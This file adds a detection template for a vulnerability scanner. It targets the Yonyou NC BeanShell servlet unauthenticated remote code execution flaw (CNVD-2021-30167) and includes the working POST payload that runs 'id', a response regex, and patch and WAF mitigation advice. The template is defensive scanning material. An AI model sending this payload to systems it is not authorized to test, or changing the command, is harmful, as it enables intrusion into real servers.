@@ -1,0 +1,85 @@
+Checked: false
+Id: 0
+VulnIde: vuln-unauth-206
+CVEId: CNVD-2021-30167
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /servlet/~ic/bsh.servlet.BshServlet
+    Headers: |
+      Content-Type: application/x-www-form-urlencoded
+    PostData: bsh.script=exec%28%22id%22%29%3B
+    AdditionalParams: ""
+    Remark: 用友 NC BeanShell servlet 未授权执行脚本，exec("id") 的输出直接回写响应
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: regex
+    ResponseIndex: 0
+    Target: body
+    Condition: match
+    Content: uid=[0-9]+.*gid=[0-9]+
+    Logic: and
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: "78"
+CvssScore: "9.8"
+Fingerprint: Yonyou NC
+Lang:
+  - all
+Tech:
+  - yonyou
+Tags:
+  - rce
+TagStatus: auto
+TagSource: auto
+CvssVector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 用友 NC BeanShell Servlet 未授权远程代码执行 (CNVD-2021-30167)
+    Description: |
+      用友 NC 的 /servlet/~ic/bsh.servlet.BshServlet 端点可在未认证情况下执行 BeanShell 脚本（公开的
+      标准 POC：POST bsh.script=exec("id")）。本模版执行只读的 id 命令并回显。
+      判定依据：响应体出现 "uid=<数字>...gid=<数字>"。
+      关于命令：只执行 "id" 这一条只读命令证明代码执行成立，不写文件、不改配置、不反弹 shell。
+      已知边界：仅影响未打 2021 年补丁的用友 NC（6.x/NC Cloud）；部署了统一网关/前置换行的版本不命中；
+      该漏洞族（BeanShell/bsh servlet）在 NC 的多个路径出现过变体，本模版覆盖最常见的 /servlet/~ic/ 路径。
+    Solution: |
+      安装用友官方 2021 年 6 月安全补丁（NC 6.5/NC Cloud 对应补丁包）；
+      临时缓解：Web 层封禁 /servlet/~ic/* （尤其 bsh.servlet.BshServlet）的公网访问，WAF 拦截 bsh.script 参数。
+    AffectedProducts: 用友 NC 6.x / NC Cloud（BeanShell servlet）
+  en:
+    Name: Yonyou NC BeanShell Servlet Unauthenticated Remote Code Execution (CNVD-2021-30167)
+    Description: |
+      The Yonyou NC /servlet/~ic/bsh.servlet.BshServlet endpoint executes BeanShell scripts without
+      authentication (public standard POC: POST bsh.script=exec("id")). This template runs the read-only id
+      command and echoes the result.
+      Judgment basis: the response body contains "uid=<number>...gid=<number>".
+      About the command: only the single read-only "id" is executed; no files are written, no configuration is changed, no reverse shell.
+      Known limitations: only affects unpatched Yonyou NC (6.x/NC Cloud) before the 2021 patch; deployments behind a
+      unified gateway/reverse proxy may not match; the BeanShell/bsh servlet family appeared on several NC paths —
+      this template covers the most common /servlet/~ic/ one.
+    Solution: |
+      Apply the official Yonyou June 2021 security patch (NC 6.5/NC Cloud counterpart);
+      interim mitigation: block /servlet/~ic/* (especially bsh.servlet.BshServlet) at the web layer and block the bsh.script parameter at the WAF.
+    AffectedProducts: Yonyou NC 6.x / NC Cloud (BeanShell servlet)
+PocType: yaml
+AddTime: 2026-10-27T00:00:00+08:00
+References: https://www.cnvd.org.cn/flaw/show/CNVD-2021-30167
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
